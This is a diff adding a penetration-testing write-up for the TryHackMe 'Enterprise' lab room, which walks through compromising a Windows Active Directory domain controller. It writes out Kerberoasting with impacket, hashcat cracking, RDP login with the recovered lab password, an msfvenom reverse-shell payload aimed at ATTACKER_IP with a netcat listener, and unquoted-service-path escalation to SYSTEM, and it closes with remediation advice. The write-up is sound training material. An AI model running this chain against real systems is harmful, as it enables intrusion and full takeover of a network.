@@ -1,1 +1,175 @@
+#  TryHackMe: Enterprise — Penetration Testing Writeup
+
+* **Platform:** TryHackMe
+* **Room:** [Enterprise](https://tryhackme.com)
+* **Difficulty:** Hard
+* **OS:** Windows (Active Directory Domain Controller)
+* **Author:** [Your Name]
+
+---
+
+## 📋 Executive Summary
+
+**Enterprise** is a Hard-level Windows Active Directory room. The primary objective of this assessment was to compromise an internal Domain Controller and achieve `NT AUTHORITY\SYSTEM` privileges.
+
+The attack chain leveraged the following key vulnerabilities:
+1. Sensitive information disclosure (hardcoded credentials) within a public GitHub repository and SMB shares.
+2. Weak password policies allowing a service account password to be cracked via **Kerberoasting**.
+3. An **Unquoted Service Path** vulnerability enabling local privilege escalation to `SYSTEM`.
+
+---
+
+## 🔍 1. Reconnaissance & Enumeration
+
+### 1.1 Nmap Scan
+An initial Nmap scan was performed to identify open ports and running services on the target machine:
+
+```bash
+nmap -sC -sV -p- -T4 -oN nmap_scan.txt <TARGET_IP>
+```
+
+**Key Open Ports:**
+* **53/tcp:** DNS
+* **80/tcp:** HTTP (IIS Default / Domain Info)
+* **88/tcp:** Kerberos
+* **135, 139, 445/tcp:** RPC & SMB
+* **389, 636/tcp:** LDAP
+* **3389/tcp:** RDP
+* **5985/tcp:** WinRM
+* **7990/tcp:** Atlassian Bitbucket
+
+The domain name `lab.enterprise.thm` was identified from the scan results and added to the `/etc/hosts` file.
+
+#### Proof of Concept — Nmap Enumeration
+![Figure 1: Nmap Full Port Scan](./PoC/01_nmap_scan.png)
+*Figure 1: Nmap scan results revealing Active Directory ports (Kerberos, LDAP, SMB) and Atlassian Bitbucket on port 7990.*
+
+---
+
+### 1.2 SMB & GitHub Enumeration
+`smbclient` was used to enumerate accessible SMB shares:
+
+```bash
+smbclient -L //<TARGET_IP>/ -N
+```
+
+Information regarding developers was uncovered inside the `Docs` and `Users` shares. Combining this with the Atlassian Bitbucket instance running on port `7990` and searching online for **"Enterprise THM GitHub"**, a public GitHub repository belonging to a developer named **Nick** was discovered. Inspecting the commit history of `management.ps1` inside the repository revealed hardcoded credentials for the user `nik`.
+
+#### Proof of Concept — SMB & OSINT Credential Discovery
+![Figure 2: SMB Share Enumeration](./PoC/02_smb_enum.png)
+*Figure 2: Enumerating anonymous SMB shares (`Docs` and `Users`) revealing internal developer details.*
+
+![Figure 3: GitHub Commit History](./PoC/03_github_commit.png)
+*Figure 3: Inspecting the Git commit history of `management.ps1` to recover hardcoded credentials for `nik`.*
+
+---
+
+## 🚪 2. Initial Access (Foothold)
+
+### 2.1 Kerberoasting
+Using the recovered credentials, the domain was queried for Service Principal Names (SPNs):
+
+```bash
+impacket-GetUserSPNs lab.enterprise.thm/nik:'<PASSWORD>' -dc-ip <TARGET_IP> -request
+```
+
+This successfully retrieved the Kerberos TGS ticket (hash) for the `bitbucket` service account.
+
+#### Proof of Concept — SPN Discovery & Ticket Extraction
+![Figure 4: Kerberoasting via GetUserSPNs](./PoC/04_kerberoasting.png)
+*Figure 4: Requesting the TGS ticket hash for the `bitbucket` service account using `impacket-GetUserSPNs`.*
+
+---
+
+### 2.2 Cracking the Hash
+The extracted TGS hash was cracked offline using `hashcat`:
+
+```bash
+hashcat -m 13100 bitbucket_hash.txt /usr/share/wordlists/rockyou.txt
+```
+* **Cracked Credentials:** `bitbucket : littlebucket`
+
+#### Proof of Concept — Offline Password Cracking
+![Figure 5: Hashcat TGS Cracking](./PoC/05_hashcat_crack.png)
+*Figure 5: Cracking the Kerberos TGS hash (`-m 13100`) with Hashcat to reveal the password `littlebucket`.*
+
+---
+
+### 2.3 RDP Access & User Flag
+Because WinRM access was restricted for this user, `xfreerdp` was used to establish an RDP session:
+
+```bash
+xfreerdp /u:bitbucket /p:littlebucket /v:<TARGET_IP> /cert:ignore
+```
+
+Once logged in, the `user.txt` flag was retrieved from the user's Desktop.
+
+#### Proof of Concept — Initial Foothold & User Flag
+![Figure 6: RDP Access and User Flag](./PoC/06_user_flag.png)
+*Figure 6: Establishing an RDP session as `bitbucket` and retrieving `user.txt` from the Desktop.*
+
+---
+
+## 👑 3. Privilege Escalation
+
+### 3.1 Enumeration with PowerUp
+`PowerUp.ps1` was transferred to the target machine to enumerate local privilege escalation vectors:
+
+```powershell
+Import-Module .\PowerUp.ps1
+Invoke-AllChecks
+```
+
+#### Proof of Concept — Local Vulnerability Enumeration
+![Figure 7: PowerUp Enumeration Results](./PoC/07_powerup_enum.png)
+*Figure 7: `Invoke-AllChecks` identifying an exploitable Unquoted Service Path in `ZeroTierOneService`.*
+
+---
+
+### 3.2 Exploiting Unquoted Service Path
+The enumeration revealed an **Unquoted Service Path** vulnerability in the **ZeroTier One** service, which runs with `LocalSystem` privileges and features write permissions along an intermediate directory in its path.
+
+A malicious executable was generated on the attacker machine using `msfvenom`:
+
+```bash
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=4444 -f exe -o ZeroTier.exe
+```
+
+After placing `ZeroTier.exe` in the writable directory and starting a Netcat listener (`nc -lvnp 4444`) on the attacker machine, the service was restarted:
+
+```powershell
+sc stop "ZeroTierOneService"
+sc start "ZeroTierOneService"
+```
+
+Upon restarting, a reverse shell was caught as `NT AUTHORITY\SYSTEM`, allowing retrieval of the root flag from `C:\Users\Administrator\Desktop\root.txt`.
+
+#### Proof of Concept — Payload Execution & Root Flag
+![Figure 8: Payload Generation and Transfer](./PoC/08_payload_placement.png)
+*Figure 8: Generating `ZeroTier.exe` with `msfvenom` and placing it in the hijackable service path directory.*
+
+![Figure 9: SYSTEM Reverse Shell and Root Flag](./PoC/09_root_flag.png)
+*Figure 9: Catching the `NT AUTHORITY\SYSTEM` reverse shell upon service restart and reading `root.txt`.*
+
+---
+
+## 🛡️ 4. Remediation & Mitigation
+
+* **Secret Management:** Remove hardcoded credentials from source code and purge sensitive data from Git commit histories.
+* **Strong Password Policy:** Enforce long, complex passwords (25+ characters) for service accounts with SPNs to mitigate Kerberoasting attacks.
+* **Quote Service Paths:** Ensure all Windows service executable paths containing spaces are enclosed within double quotes (`" "`).
+
+---
+
+## 📂 Repository Screenshot Structure (`PoC/`)
+Ensure your screenshots match the filenames below inside your `PoC/` folder:
+* `01_nmap_scan.png`
+* `02_smb_enum.png`
+* `03_github_commit.png`
+* `04_kerberoasting.png`
+* `05_hashcat_crack.png`
+* `06_user_flag.png`
+* `07_powerup_enum.png`
+* `08_payload_placement.png`
+* `09_root_flag.png`
 
